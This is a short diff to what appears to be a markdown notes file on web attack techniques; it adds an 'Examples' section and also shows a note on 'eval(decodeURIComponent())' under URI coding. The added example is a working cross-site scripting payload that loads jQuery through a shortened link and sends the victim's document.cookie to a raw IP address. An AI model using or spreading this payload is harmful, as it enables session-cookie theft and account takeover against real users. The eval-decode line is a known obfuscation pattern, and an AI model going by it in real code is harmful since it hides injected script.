@@ -1,3 +1,9 @@
+#Examples
+
+Use JQuery AJAX get request to CORS configured server
+
+    <script src='http://goo.gl/8LXprn'></script><script>$.get('http://52.13.21.28', {cookies:document.cookie})</script>
+
 #Jquery
 
 
@@ -40,6 +46,7 @@ US-ASCII characters excluding CTLs, whitespace, DQUOTE, comma, semicolon, and ba
 
 ##URI coding
 `eval(decodeURIComponent())`
+
 
 
 #References
